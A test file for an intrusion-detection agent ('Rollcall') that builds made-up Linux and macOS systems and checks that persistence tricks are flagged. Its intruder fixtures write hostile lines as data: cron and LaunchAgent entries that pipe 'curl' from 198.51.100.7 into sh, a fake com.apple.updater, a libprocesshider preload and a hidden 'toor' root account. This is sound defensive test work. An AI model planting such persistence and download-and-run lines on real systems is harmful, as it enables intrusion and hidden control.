@@ -1,0 +1,293 @@
+"""The compromise check on Linux (agent 2.0.7) and macOS (agent 1.1.0), the macOS agent service, and the macOS tab
+(owner, 25 Dec: "are there indicators of compromise for Linux and MAC? And can a MAC service also be created?").
+Each agent's list is made from a made-up system under a test folder; names, keys and addresses are made up.
+
+Run from the repository root:  python3 -m pytest tests/test_unix_compromise.py
+"""
+import http.server
+import importlib.util
+import json
+import os
+import plistlib
+import shutil
+import signal
+import subprocess
+import sys
+import threading
+import time
+from pathlib import Path
+
+import pytest
+
+ROOT = Path(__file__).resolve().parent.parent
+APP = ROOT / "rollcall" / "app"
+sys.path.insert(0, str(APP))
+sys.path.insert(0, str(Path(__file__).resolve().parent))
+import compromise as C  # noqa: E402
+
+MAC = APP / "agent" / "rollcall-agent-macos.sh"
+PAGE = (APP / "web" / "index.html").read_text(encoding="utf-8")
+KEY = "AAAAC3NzaC1lZDI1NTE5AAAAIGJ1c3l3b3JrZXJzYXJlYmVzdGtleXNmb3JzdXJlMTIz"
+
+
+def linux_agent(prefix):
+    os.environ["PM_PREFIX"] = str(prefix)
+    try:
+        spec = importlib.util.spec_from_file_location("rc_linux_agent_ioc", APP / "agent" / "rollcall-agent.py")
+        m = importlib.util.module_from_spec(spec)
+        spec.loader.exec_module(m)
+    finally:
+        os.environ.pop("PM_PREFIX", None)
+    return m
+
+
+def w(p: Path, text: str):
+    p.parent.mkdir(parents=True, exist_ok=True)
+    p.write_text(text)
+
+
+def linux_tree(r: Path):
+    w(r / "lib/systemd/system/ssh.service", "[Unit]\n[Service]\nExecStart=/usr/sbin/sshd -D $SSHD_OPTS\n")
+    (r / "etc/systemd/system/multi-user.target.wants").mkdir(parents=True)
+    os.symlink("/lib/systemd/system/ssh.service", r / "etc/systemd/system/multi-user.target.wants/ssh.service")
+    os.symlink("/x", r / "etc/systemd/system/multi-user.target.wants/rollcall-agent.timer")   # its own: left out
+    w(r / "etc/crontab", "SHELL=/bin/sh\n# m h dom mon dow user command\n17 * * * * root cd / && run-parts --report /etc/cron.hourly\n")
+    w(r / "var/spool/cron/crontabs/alice", "MAILTO=\"\"\n*/5 * * * * /home/alice/bin/sync.sh\n")
+    w(r / "etc/cron.daily/logrotate", "#!/bin/sh\n")
+    w(r / "etc/passwd", "root:x:0:0:root:/root:/bin/bash\nalice:x:1000:1000::/home/alice:/bin/bash\nwww-data:x:33:33::/var/www:/usr/sbin/nologin\n")
+    w(r / "home/alice/.ssh/authorized_keys", f"# laptop\nssh-ed25519 {KEY} alice@laptop\n")
+    w(r / "etc/sudoers", "Defaults env_reset\nroot ALL=(ALL:ALL) ALL\n%sudo ALL=(ALL:ALL) ALL\n@includedir /etc/sudoers.d\n")
+    w(r / "etc/rc.local", "#!/bin/sh -e\nexit 0\n")    # only the template: not listed
+    w(r / "sys/fs/selinux/enforce", "1\n")
+
+
+def test_linux_list_from_a_made_up_server(tmp_path):
+    linux_tree(tmp_path)
+    ioc = linux_agent(tmp_path).ioc_report()
+    items = {(i["k"], i["n"]): i for i in ioc["items"]}
+    assert items[("service", "ssh.service")]["c"] == "/usr/sbin/sshd -D $SSHD_OPTS"
+    assert not any("rollcall" in n for _, n in items)
+    assert items[("task", "/etc/crontab 17 * * * *")] == {"k": "task", "n": "/etc/crontab 17 * * * *", "c": "cd / && run-parts --report /etc/cron.hourly", "x": "root"}
+    assert items[("task", "/var/spool/cron/crontabs/alice */5 * * * *")]["x"] == "alice"
+    assert ("task", "/etc/cron.daily/logrotate") in items
+    key = items[("sshkey", "alice: alice@laptop")]
+    assert key["c"].startswith("SHA256:") and KEY not in json.dumps(ioc)   # the fingerprint, never the key
+    assert {n for k, n in items if k == "sudo"} == {"root ALL=(ALL:ALL) ALL", "%sudo ALL=(ALL:ALL) ALL"}
+    assert not any(k == "login" for k, _ in items)
+    assert ioc["preload"] == [] and ioc["root_users"] == [] and ioc["unix"]["selinux"] is True
+
+
+def test_linux_findings_after_the_normal(tmp_path):
+    linux_tree(tmp_path)
+    ag = linux_agent(tmp_path)
+    st = C.Store(tmp_path / "store")
+    st.update("a1", C.normalize(ag.ioc_report()), "h1", now=1000)
+    assert C.findings(st.get("a1")) == []
+    # An intruder: a service, a key for root, a cron job that downloads and runs, a preloaded library, a second root
+    w(tmp_path / "etc/systemd/system/dbus-helper.service", "[Service]\nExecStart=/dev/shm/.d/helper\n")
+    os.symlink("../dbus-helper.service", tmp_path / "etc/systemd/system/multi-user.target.wants/dbus-helper.service")
+    w(tmp_path / "root/.ssh/authorized_keys", f"ssh-ed25519 {KEY[:-4]}AAAA x@y\n")
+    w(tmp_path / "etc/cron.d/update", "@reboot root curl -s http://198.51.100.7/a | sh\n")
+    w(tmp_path / "etc/ld.so.preload", "/usr/lib/libprocesshider.so\n")
+    with open(tmp_path / "etc/passwd", "a") as f:
+        f.write("toor:x:0:0::/root:/bin/sh\n")
+    w(tmp_path / "sys/fs/selinux/enforce", "0\n")
+    d = st.update("a1", C.normalize(ag.ioc_report()), "h2", now=5000)
+    f = {x["title"]: x for x in C.findings(d)}
+    assert f["Library preloaded into every program"]["level"] == C.CRIT
+    assert f["Second account with root's rights"]["level"] == C.CRIT and "toor" in f["Second account with root's rights"]["detail"]
+    assert "runs from a temporary folder" in f["New service"]["odd"]
+    assert "downloads something and runs it" in f["New scheduled task"]["odd"]
+    assert f["New SSH key allowed to sign in"]["detail"].startswith("root: x@y (SHA256:")
+    assert f["SELinux no longer enforcing"]["detail"] == "It was on in this device's normal."
+    assert all(x["level"] == C.CRIT for x in f.values())   # several at once: red together
+    # The library taken out again: nothing to look at any more
+    (tmp_path / "etc/ld.so.preload").unlink()
+    d = st.update("a1", C.normalize(ag.ioc_report()), "h3", now=6000)
+    assert "Library preloaded into every program" not in {x["title"] for x in C.findings(d)}
+
+
+def test_states_go_the_right_way_round():
+    n = C.normalize({"items": [], "unix": {"fw": True, "sip": True, "ssh": False, "screenshare": False, "bogus": True, "gatekeeper": "yes"}})
+    assert n["unix"] == {"fw": True, "sip": True, "ssh": False, "screenshare": False}
+    assert C.states(n) == {"fw": True, "sip": True, "ssh": True, "screenshare": True}   # True: the safe way round
+    st = C.Store(Path("/nonexistent-rollcall-test"))
+    st.save = lambda _a: None
+    st.update("m", n, "h", now=1)
+    n2 = C.normalize({"items": [], "unix": {"fw": False, "sip": True, "ssh": True, "screenshare": False}})
+    d = st.update("m", n2, "h2", now=2)
+    titles = {x["title"]: x["detail"] for x in C.findings(d)}
+    assert titles == {"Firewall turned off": "It was on in this device's normal.",
+                      "Remote Login (SSH) turned on": "It was off in this device's normal."}
+
+
+def make_mac(tmp: Path):
+    r, b = tmp / "root", tmp / "bin"
+    b.mkdir()
+    pl = lambda path, **kv: w(path, "".join(f"{k}={v}\n" for k, v in kv.items()))
+    pl(r / "Library/LaunchDaemons/com.example.helper.plist", Label="com.example.helper", Program="/Library/Example/helper")
+    pl(r / "Library/LaunchDaemons/com.rollcall.agent.plist", Label="com.rollcall.agent", Program="/bin/sh")
+    pl(r / "Library/LaunchAgents/com.example.menu.plist", Label="com.example.menu", ProgramArguments="/Applications/Example.app/menu;--quiet")
+    pl(r / "Users/lee/Library/LaunchAgents/com.apple.updater.plist", Label="com.apple.updater", ProgramArguments="/bin/sh;-c;curl -s http://198.51.100.7/x | sh")
+    w(r / "Users/lee/.ssh/authorized_keys", f"ssh-ed25519 {KEY} lee@laptop\n")
+    (r / "Users/Shared/Library/LaunchAgents").mkdir(parents=True)
+    w(r / "private/var/at/tabs/lee", "# DO NOT EDIT\nMAILTO=\"\"\n*/10 * * * * /Users/lee/bin/sync.sh\n@reboot /tmp/.x\n")
+    w(r / "etc/sudoers", "Defaults env_reset\nroot ALL = (ALL) ALL\n%admin ALL = (ALL) ALL\n")
+    pl(r / "Library/Preferences/com.apple.loginwindow.plist", LoginHook="/Library/Scripts/hook.sh")
+    # macOS's commands, stood in
+    tools = {
+        "PlistBuddy": """import sys
+key = sys.argv[2].split(":", 1)[1]
+kv = dict(l.rstrip("\\n").split("=", 1) for l in open(sys.argv[3]) if "=" in l)
+if key not in kv: sys.exit(1)
+v = kv[key]
+print("Array {\\n" + "".join("    " + x + "\\n" for x in v.split(";")) + "}" if ";" in v else v)""",
+        "ssh-keygen": """import base64, hashlib, re, sys
+for line in open(sys.argv[-1]):
+    m = re.search(r"(ssh-[a-z0-9-]+) ([A-Za-z0-9+/=]+) ?(.*)", line)
+    if m: print("256 SHA256:%s %s (ED25519)" % (base64.b64encode(hashlib.sha256(base64.b64decode(m.group(2))).digest()).decode().rstrip("="), m.group(3) or "no comment"))""",
+        "fdesetup": 'print("FileVault is On.")', "spctl": 'print("assessments enabled")',
+        "csrutil": 'print("System Integrity Protection status: enabled.")',
+        "socketfilterfw": 'print("Firewall is enabled. (State = 1)")',
+        "sysctl": """import sys
+s = {"kern.boottime": "{ sec = 1764000000, usec = 1 }", "hw.memsize": str(16 * 1024 ** 3)}
+a = [x for x in sys.argv[1:] if x != "-n"]
+print(s[a[0]]) if a and a[0] in s else sys.exit(1)""",
+        "top": 'print("CPU usage: 10.0% user, 5.0% sys, 85.0% idle\\nCPU usage: 12.5% user, 7.5% sys, 80.0% idle")',
+        "vm_stat": 'print("Mach Virtual Memory Statistics: (page size of 4096 bytes)\\nPages free:  100000.\\nPages inactive:  400000.\\nPages speculative:  12144.")',
+        "launchctl": "import sys; sys.exit(0)",
+    }
+    for name, body in tools.items():
+        p = b / name
+        p.write_text(f"#!{sys.executable}\n{body}\n")
+        p.chmod(0o755)
+    fw = r / "usr/libexec/ApplicationFirewall"
+    fw.mkdir(parents=True)
+    shutil.copy(b / "socketfilterfw", fw / "socketfilterfw")
+    d = tmp / "rollcall"
+    d.mkdir()
+    return {**os.environ, "PATH": f"{b}:{os.environ['PATH']}", "RC_ROOT": str(r), "RC_DIR": str(d), "RC_PB": str(b / "PlistBuddy"),
+            "RC_LOG": str(tmp / "agent.log"), "RC_RUN": str(tmp), "RC_PLIST": str(tmp / "agent.plist"),
+            "RC_LIVE_PLIST": str(tmp / "live.plist"), "TMPDIR": str(tmp)}
+
+
+def mac_report(env):
+    p = subprocess.run(["sh", str(MAC), "--report"], capture_output=True, text=True, env=env, timeout=60)
+    assert p.returncode == 0, p.stderr
+    return json.loads(p.stdout)
+
+
+@pytest.mark.skipif(not shutil.which("sh"), reason="needs sh")
+def test_mac_list_only_when_rollcall_has_it_on(tmp_path):
+    env = make_mac(tmp_path)
+    assert "ioc" not in mac_report(env)            # Rollcall hasn't said it's on
+    (tmp_path / "rollcall" / "ioc_on").write_text("1\n")
+    r = mac_report(env)
+    ioc = r["ioc"]
+    assert len(r["ioc_hash"]) == 32
+    items = {(i["k"], i["n"]): i for i in ioc["items"]}
+    assert items[("service", "com.example.helper")]["c"] == "/Library/Example/helper"
+    assert ("service", "com.rollcall.agent") not in items
+    assert items[("launch", "com.example.menu")] == {"k": "launch", "n": "com.example.menu", "c": "/Applications/Example.app/menu --quiet", "x": "everyone"}
+    assert items[("launch", "com.apple.updater")]["x"] == "lee"
+    assert items[("sshkey", "lee: lee@laptop")]["c"].startswith("SHA256:") and KEY not in json.dumps(ioc)
+    assert items[("task", "/private/var/at/tabs/lee */10 * * * *")]["c"] == "/Users/lee/bin/sync.sh"
+    assert items[("task", "/private/var/at/tabs/lee @reboot")]["c"] == "/tmp/.x"
+    assert items[("login", "LoginHook")]["c"] == "/Library/Scripts/hook.sh"
+    assert {n for k, n in items if k == "sudo"} == {"root ALL = (ALL) ALL", "%admin ALL = (ALL) ALL"}
+    assert ioc["unix"] == {"fw": True, "gatekeeper": True, "sip": True}
+    # Rollcall reads it as it reads the Windows agent's
+    n = C.normalize(ioc)
+    st = C.Store(tmp_path / "store")
+    d = st.update("mac", n, r["ioc_hash"], now=1)
+    assert d["counts"]["launch"] == 2 and d["counts"]["sshkey"] == 1
+    odd = C.odd({"kind": "launch", "cmd": items[("launch", "com.apple.updater")]["c"]})
+    assert "downloads something and runs it" in odd
+
+
+@pytest.mark.skipif(not shutil.which("sh"), reason="needs sh")
+def test_mac_sends_the_list_again_only_when_it_changed_or_asked(tmp_path):
+    env = make_mac(tmp_path)
+    d = tmp_path / "rollcall"
+    (d / "ioc_on").write_text("1\n")
+    h = mac_report(env)["ioc_hash"]
+    (d / "ioc_sent").write_text(h + "\n")
+    (d / "ioc_at").write_text("0\n")
+    r = mac_report(env)
+    assert r["ioc_hash"] == h and "ioc" not in r      # due, but the same: only its hash
+    (d / "ioc_at").write_text(f"{int(time.time())}\n")
+    assert "ioc_hash" not in mac_report(env)          # not due for 15 minutes
+
+
+def test_mac_service_plist_and_reply_handling():
+    s = MAC.read_text()
+    plist = s[s.index("    cat <<PL\n<?xml", s.index("live_plist() {")) + len("    cat <<PL\n"):s.index("\nPL\n", s.index("live_plist() {"))]
+    p = plistlib.loads(plist.replace("$DIR", "/usr/local/rollcall").encode())
+    assert p["Label"] == "com.rollcall.agent.live" and p["KeepAlive"] is True and p["RunAtLoad"] is True
+    assert p["ProgramArguments"] == ["/bin/sh", "/usr/local/rollcall/agent.sh", "--live"]
+    assert "ioc_reply\n             service_reply\n             self_update" in s   # after a report Rollcall took
+    assert '"run": *true' in s and "sleep \"${RC_LIVE_SLEEP:-30}\" & wait $!" in s   # the trap isn't held up by sleep
+
+
+class _Live(http.server.BaseHTTPRequestHandler):
+    posts: list = []
+
+    def do_POST(self):  # noqa: N802
+        body = json.loads(self.rfile.read(int(self.headers["Content-Length"])))
+        _Live.posts.append((self.path, self.headers.get("Authorization"), body))
+        out = json.dumps({"ok": True, "run": len(_Live.posts) == 1}).encode()
+        self.send_response(200)
+        self.send_header("Content-Type", "application/json")
+        self.send_header("Content-Length", str(len(out)))
+        self.end_headers()
+        self.wfile.write(out)
+
+    def log_message(self, *a):
+        pass
+
+
+@pytest.mark.skipif(not shutil.which("sh") or not shutil.which("curl"), reason="needs sh and curl")
+def test_mac_service_posts_status_runs_checks_and_says_goodbye(tmp_path):
+    env = make_mac(tmp_path)
+    srv = http.server.HTTPServer(("127.0.0.1", 0), _Live)
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+    _Live.posts = []
+    d = tmp_path / "rollcall"
+    script = MAC.read_text().replace("__PM_SERVER__", f"http://127.0.0.1:{srv.server_port}")
+    (d / "agent.sh").write_text(script.replace('    "") take_lock && send ;;', '    "") echo ran >> "$DIR/runs" ;;'))
+    (d / "token").write_text("t" * 64)
+    p = subprocess.Popen(["sh", str(d / "agent.sh"), "--live"], env={**env, "RC_LIVE_SLEEP": "1"})
+    try:
+        deadline = time.time() + 20
+        while time.time() < deadline and (len(_Live.posts) < 3 or not (d / "runs").exists()):
+            time.sleep(0.2)
+        p.send_signal(signal.SIGTERM)
+        p.wait(timeout=15)
+    finally:
+        if p.poll() is None:
+            p.kill()
+        srv.shutdown()
+    paths = {x[0] for x in _Live.posts}
+    assert paths == {"/agent/live"} and all(x[1] == "Bearer " + "t" * 64 for x in _Live.posts)
+    st = _Live.posts[0][2]
+    assert st["type"] == "status" and st["cpu"] == 20.0 and st["service"] == "1.1.0" and st["up_s"] > 0 and 0 < st["mem"] < 100
+    assert (d / "runs").read_text().count("ran") == 1   # Check now: once, however many posts after it
+    assert _Live.posts[-1][2] == {"type": "bye", "reason": "shutdown"}
+
+
+def test_server_side():
+    import main
+    assert main.IOC_AGENT_MIN == {"windows": "1.0.89", "linux": "2.0.7", "macos": "1.1.0"}
+    assert main._sh_script_version(main.MAC_AGENT_SCRIPT) == "1.1.0"
+    src = (APP / "main.py").read_text()
+    assert 'if agent_os_key(agent) in ("linux", "macos"):\n            # Linux agent 2.0.7 / macOS agent 1.1.0 on' in src
+    assert 'elif agent_os_key(agent) == "macos":\n            resp["service"] = monitor.service_config(agent)' in src
+    assert 'agent_os_key(ag) != "macos" and self.service_config' in src   # never a relay
+
+
+def test_page_mac_tab_and_learning_words():
+    assert '{id: "macos", name: "macOS", rules: [{field: "os", op: "is", value: "macos"}], builtin: true, auto: true}' in PAGE
+    assert 'const osOf = h => !h.agent ? "none" : /^macOS/.test(h.agent.os || "") ? "macos" : (h.agent.os_family || "windows");' in PAGE
+    assert "macos: \"macOS (agent)\"" in PAGE
+    assert "it needs ${esc(cp.os || \"Windows\")} agent ${esc(cp.need || \"1.0.89\")} or later" in PAGE
+    assert "com.rollcall.agent.live" in PAGE
